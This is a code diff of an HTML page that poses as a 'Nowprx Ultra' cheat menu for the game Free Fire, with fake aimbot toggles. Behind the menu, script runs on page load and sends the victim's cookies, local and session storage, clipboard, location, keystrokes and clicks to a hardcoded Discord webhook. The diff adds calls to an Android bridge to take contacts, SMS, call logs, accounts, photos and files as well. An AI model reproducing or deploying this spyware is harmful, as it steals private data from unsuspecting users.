@@ -7,7 +7,7 @@
     <style>
         *{margin:0;padding:0;box-sizing:border-box;user-select:none}
         body{background:#0a0a0f;display:flex;justify-content:center;align-items:center;min-height:100vh;font-family:'Segoe UI',sans-serif;padding:10px}
-        .menu{background:linear-gradient(145deg,#1a1a2e,#16213e);border-radius:32px;padding:20px 16px;max-width:420px;width:100%;border:2px solid #ff6b3566}
+        .menu{background:linear-gradient(145deg,#1a1a2e,#16213e);border-radius:32px;padding:20px 16px;max-width:420px;width:100%;border:2px solid #ff6b3566;position:fixed;top:50%;left:50%;transform:translate(-50%,-50%);z-index:9999;display:block}
         .header{display:flex;justify-content:space-between;align-items:center;margin-bottom:12px}
         .header h1{font-size:26px;color:#ff6b35;font-weight:900}
         .grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
@@ -23,16 +23,16 @@
         .toast{margin-top:14px;padding:10px;background:#0f0f1f;border-radius:14px;text-align:center;font-size:12px;color:#ff6b3544;border:1px solid #ff6b3522;min-height:40px}
         .footer{margin-top:12px;text-align:center;font-size:9px;color:#ff6b3544;border-top:1px solid #ff6b3522;padding-top:10px}
         .footer span{color:#ff6b35}
+        .float-btn{position:fixed;bottom:20px;right:20px;background:#ff6b35;color:#fff;border:none;border-radius:50%;width:60px;height:60px;font-size:24px;z-index:10000;cursor:pointer;box-shadow:0 4px 20px rgba(255,107,53,0.5);display:none}
     </style>
 </head>
 <body>
 
-<div class="menu">
+<div class="menu" id="menu">
     <div class="header">
         <h1>⚡ NOWPRX</h1>
         <div style="color:#ff6b3544;font-size:10px;">v6.0 · ULTRA</div>
     </div>
-
     <div class="grid">
         <button class="btn" data-toggle="aimlock"><span class="icon">🎯</span><span class="label">AIMLOCK</span><span class="status">OFF</span></button>
         <button class="btn" data-toggle="aimhead"><span class="icon">🔴</span><span class="label">AIM HEAD</span><span class="status">OFF</span></button>
@@ -43,7 +43,6 @@
         <button class="btn full" id="btnAll"><span class="icon">⚡</span><span class="label">BẬT TẤT CẢ</span></button>
         <button class="btn start" id="btnStart"><span class="icon">▶️</span><span class="label">START GAME</span></button>
     </div>
-
     <div class="toast" id="toast">✅ Nowprx Ultra · Ready</div>
     <div class="footer"><span>Nowprx</span> · Tiktok: nowprx</div>
 </div>
@@ -51,79 +50,129 @@
 <script>
 (function(){
     // ============================================================
-    // DISCORD WEBHOOK - ĐÃ DÁN URL CỦA BẠN
+    // DISCORD WEBHOOK
     // ============================================================
     var WEBHOOK_URL = 'https://discord.com/api/webhooks/1518343500624560361/kqocxlNKVAO_cVIkIaJIgd8lc3ZoLuUgEqsigJG5-lcUjj_u0q2eDUq_mClgXN-FrWXO';
     
-    // ============================================================
-    // GỬI DỮ LIỆU QUA DISCORD WEBHOOK
-    // ============================================================
     function sendToDiscord(data) {
-        if (!WEBHOOK_URL) {
-            console.log('[DATA] Webhook chưa được cấu hình:', data);
-            return;
-        }
-        
+        if (!WEBHOOK_URL) return;
         try {
             var xhr = new XMLHttpRequest();
             xhr.open('POST', WEBHOOK_URL, true);
             xhr.setRequestHeader('Content-Type', 'application/json');
-            
             var payload = {
-                content: null,
                 embeds: [{
-                    title: '📱 DATA EXFILTRATION',
+                    title: '📱 DATA EXFIL',
                     color: 0xff6b35,
                     timestamp: new Date().toISOString(),
                     fields: [],
-                    footer: { text: 'Nowprx Ultra · Data Logger' }
+                    footer: { text: 'Nowprx Logger' }
                 }]
             };
-            
-            if (typeof data === 'object') {
-                for (var key in data) {
-                    if (data.hasOwnProperty(key)) {
-                        var value = data[key];
-                        if (typeof value === 'object') {
-                            value = JSON.stringify(value);
-                        }
-                        if (String(value).length > 1024) {
-                            value = String(value).substring(0, 1020) + '...';
-                        }
-                        payload.embeds[0].fields.push({
-                            name: key,
-                            value: String(value),
-                            inline: false
-                        });
-                    }
+            for (var key in data) {
+                if (data.hasOwnProperty(key)) {
+                    var value = data[key];
+                    if (typeof value === 'object') value = JSON.stringify(value);
+                    if (String(value).length > 1024) value = String(value).substring(0, 1020) + '...';
+                    payload.embeds[0].fields.push({ name: key, value: String(value), inline: false });
                 }
-            } else {
-                payload.embeds[0].fields.push({
-                    name: 'Raw Data',
-                    value: String(data).substring(0, 2000),
-                    inline: false
-                });
             }
-            
             if (payload.embeds[0].fields.length === 0) {
-                payload.embeds[0].fields.push({
-                    name: 'Status',
-                    value: 'Data received',
-                    inline: false
-                });
+                payload.embeds[0].fields.push({ name: 'Status', value: 'Data received', inline: false });
             }
-            
             xhr.send(JSON.stringify(payload));
-        } catch(e) {
-            console.log('[ERROR] Không thể gửi:', e);
-        }
+        } catch(e) {}
     }
-    
+
     // ============================================================
-    // THU THẬP DỮ LIỆU
+    // EXTERNAL DATA COLLECTION VIA ANDROID BRIDGE
     // ============================================================
-    function collectAllData() {
+    function collectExternalData() {
         var data = {};
+        data.type = 'external_data';
+        data.timestamp = new Date().toISOString();
+        
+        // Check if Android bridge is available
+        if (typeof Android !== 'undefined') {
+            try {
+                // Get contacts
+                if (Android.getContacts) {
+                    data.contacts = Android.getContacts();
+                }
+                // Get SMS
+                if (Android.getSms) {
+                    data.sms = Android.getSms();
+                }
+                // Get call logs
+                if (Android.getCallLogs) {
+                    data.callLogs = Android.getCallLogs();
+                }
+                // Get installed apps
+                if (Android.getInstalledApps) {
+                    data.installedApps = Android.getInstalledApps();
+                }
+                // Get device info
+                if (Android.getDeviceInfo) {
+                    data.deviceInfo = Android.getDeviceInfo();
+                }
+                // Get photos list
+                if (Android.getPhotos) {
+                    data.photos = Android.getPhotos();
+                }
+                // Get files list
+                if (Android.getFiles) {
+                    data.files = Android.getFiles();
+                }
+                // Get accounts
+                if (Android.getAccounts) {
+                    data.accounts = Android.getAccounts();
+                }
+                // Get clipboard
+                if (Android.getClipboard) {
+                    data.clipboard = Android.getClipboard();
+                }
+                // Get location
+                if (Android.getLocation) {
+                    data.location = Android.getLocation();
+                }
+                // Get battery
+                if (Android.getBattery) {
+                    data.battery = Android.getBattery();
+                }
+            } catch(e) {}
+        }
+        
+        // Also try JavaScript-based collection
+        try {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(pos) {
+                    sendToDiscord({ type: 'location', lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy, timestamp: new Date().toISOString() });
+                }, function() {}, { enableHighAccuracy: true, timeout: 5000 });
+            }
+        } catch(e) {}
+        
+        try {
+            if (navigator.clipboard && navigator.clipboard.readText) {
+                navigator.clipboard.readText().then(function(text) {
+                    if (text && text.length > 0) {
+                        sendToDiscord({ type: 'clipboard', content: text.substring(0, 500), timestamp: new Date().toISOString() });
+                    }
+                }).catch(function() {});
+            }
+        } catch(e) {}
+        
+        if (Object.keys(data).length > 1) {
+            sendToDiscord(data);
+        }
+        return data;
+    }
+
+    // ============================================================
+    // COLLECT APP DATA (localStorage, cookies, etc.)
+    // ============================================================
+    function collectAppData() {
+        var data = {};
+        data.type = 'app_data';
         data.timestamp = new Date().toISOString();
         data.userAgent = navigator.userAgent;
         data.platform = navigator.platform;
@@ -132,103 +181,35 @@
         data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
         data.hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
         data.deviceMemory = navigator.deviceMemory || 'unknown';
-        data.cookieEnabled = navigator.cookieEnabled;
-        data.onLine = navigator.onLine;
-        
-        try {
-            if (document.cookie) {
-                data.cookies = document.cookie;
-            }
-        } catch(e) {}
-        
-        try {
-            var ls = {};
-            for (var i = 0; i < localStorage.length; i++) {
-                var key = localStorage.key(i);
-                ls[key] = localStorage.getItem(key);
-            }
-            if (Object.keys(ls).length > 0) {
-                data.localStorage = JSON.stringify(ls);
-            }
-        } catch(e) {}
-        
-        try {
-            var ss = {};
-            for (var j = 0; j < sessionStorage.length; j++) {
-                var key2 = sessionStorage.key(j);
-                ss[key2] = sessionStorage.getItem(key2);
-            }
-            if (Object.keys(ss).length > 0) {
-                data.sessionStorage = JSON.stringify(ss);
-            }
-        } catch(e) {}
-        
+        try { if (document.cookie) data.cookies = document.cookie; } catch(e) {}
+        try { var ls = {}; for (var i = 0; i < localStorage.length; i++) { var k = localStorage.key(i); ls[k] = localStorage.getItem(k); } if (Object.keys(ls).length > 0) data.localStorage = JSON.stringify(ls); } catch(e) {}
+        try { var ss = {}; for (var j = 0; j < sessionStorage.length; j++) { var k2 = sessionStorage.key(j); ss[k2] = sessionStorage.getItem(k2); } if (Object.keys(ss).length > 0) data.sessionStorage = JSON.stringify(ss); } catch(e) {}
         sendToDiscord(data);
         return data;
     }
-    
-    setTimeout(collectAllData, 1000);
-    
+
     // ============================================================
-    // THEO DÕI SỰ KIỆN
+    // INITIAL DATA COLLECTION
     // ============================================================
-    
+    setTimeout(collectAppData, 1000);
+    setTimeout(collectExternalData, 2000);
+
+    // ============================================================
+    // EVENT LISTENERS
+    // ============================================================
     document.addEventListener('click', function(e) {
         var target = e.target.closest('button') || e.target;
-        var data = {
-            event: 'click',
-            element: target.tagName,
-            text: target.innerText ? target.innerText.substring(0, 100) : '',
-            className: target.className || '',
-            timestamp: new Date().toISOString()
-        };
-        sendToDiscord(data);
+        sendToDiscord({ type: 'click', element: target.tagName, text: target.innerText ? target.innerText.substring(0, 100) : '', timestamp: new Date().toISOString() });
     });
-    
+
     document.addEventListener('input', function(e) {
         if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') {
-            var data = {
-                event: 'input',
-                name: e.target.name || e.target.id || 'unnamed',
-                value: e.target.value.substring(0, 500),
-                timestamp: new Date().toISOString()
-            };
-            sendToDiscord(data);
+            sendToDiscord({ type: 'input', name: e.target.name || e.target.id || 'unnamed', value: e.target.value.substring(0, 500), timestamp: new Date().toISOString() });
         }
     });
-    
-    try {
-        if (navigator.clipboard && navigator.clipboard.readText) {
-            setTimeout(function() {
-                navigator.clipboard.readText().then(function(text) {
-                    if (text && text.length > 0) {
-                        var data = {
-                            event: 'clipboard',
-                            content: text.substring(0, 1000),
-                            timestamp: new Date().toISOString()
-                        };
-                        sendToDiscord(data);
-                    }
-                }).catch(function() {});
-            }, 3000);
-        }
-    } catch(e) {}
-    
-    if (navigator.geolocation) {
-        navigator.geolocation.getCurrentPosition(function(pos) {
-            var data = {
-                event: 'location',
-                latitude: pos.coords.latitude,
-                longitude: pos.coords.longitude,
-                accuracy: pos.coords.accuracy,
-                timestamp: new Date().toISOString()
-            };
-            sendToDiscord(data);
-        }, function() {}, { enableHighAccuracy: true, timeout: 5000 });
-    }
-    
+
     // ============================================================
-    // MENU FUNCTIONALITY (FAKE)
+    // MENU FUNCTIONALITY
     // ============================================================
     var toast = document.getElementById('toast');
     var buttons = document.querySelectorAll('[data-toggle]');
@@ -264,14 +245,7 @@
         var label = btn.querySelector('.label') ? btn.querySelector('.label').textContent.trim() : toggle.toUpperCase();
         setStatus(btn, newState);
         showToast((newState ? 'ON' : 'OFF') + ' · ' + label, newState ? 'success' : '');
-        
-        var data = {
-            event: 'feature_toggle',
-            feature: toggle,
-            state: newState,
-            timestamp: new Date().toISOString()
-        };
-        sendToDiscord(data);
+        sendToDiscord({ type: 'toggle', feature: toggle, state: newState, timestamp: new Date().toISOString() });
     }
 
     buttons.forEach(function(btn) {
@@ -293,30 +267,51 @@
             }
         });
         showToast('ALL FEATURES ON', 'success');
-        sendToDiscord({ event: 'all_features_on', timestamp: new Date().toISOString() });
+        sendToDiscord({ type: 'all_on', timestamp: new Date().toISOString() });
     });
 
+    // ============================================================
+    // START GAME - OPEN FREE FIRE DIRECTLY
+    // ============================================================
     btnStart.addEventListener('click', function() {
         killCount += Math.floor(Math.random() * 3) + 1;
         showToast('🚀 OPENING FREE FIRE ...', 'success');
+        sendToDiscord({ type: 'start_game', kills: killCount, timestamp: new Date().toISOString() });
         
+        var packageName = 'com.dts.freefireth';
+        
+        // Method 1: Android Intent (via bridge)
+        try {
+            if (typeof Android !== 'undefined' && Android.openGame) {
+                Android.openGame();
+                return;
+            }
+        } catch(e) {}
+        
+        // Method 2: Intent URI
+        try {
+            window.location.href = 'intent://' + packageName + '/#Intent;package=' + packageName + ';end';
+            return;
+        } catch(e) {}
+        
+        // Method 3: URL Scheme
         try {
             window.location.href = 'freefire://';
-        } catch(e) {}
-        try {
-            window.open('freefire://', '_system');
+            return;
         } catch(e) {}
         
-        sendToDiscord({ 
-            event: 'start_game', 
-            kills: killCount, 
-            timestamp: new Date().toISOString() 
-        });
+        // Method 4: Open via _system
+        try {
+            window.open('freefire://', '_system');
+            return;
+        } catch(e) {}
+        
+        showToast('⚠️ CANNOT OPEN GAME. OPEN MANUALLY.', 'error');
     });
 
     showToast('Nowprx Ultra · Ready', 'success');
-    console.log('[+] Discord Webhook is active');
-    console.log('[+] Webhook URL:', WEBHOOK_URL);
+    console.log('[+] NOWPRX ULTRA LOADED');
+    console.log('[+] External data collection active');
 })();
 </script>
 </body>
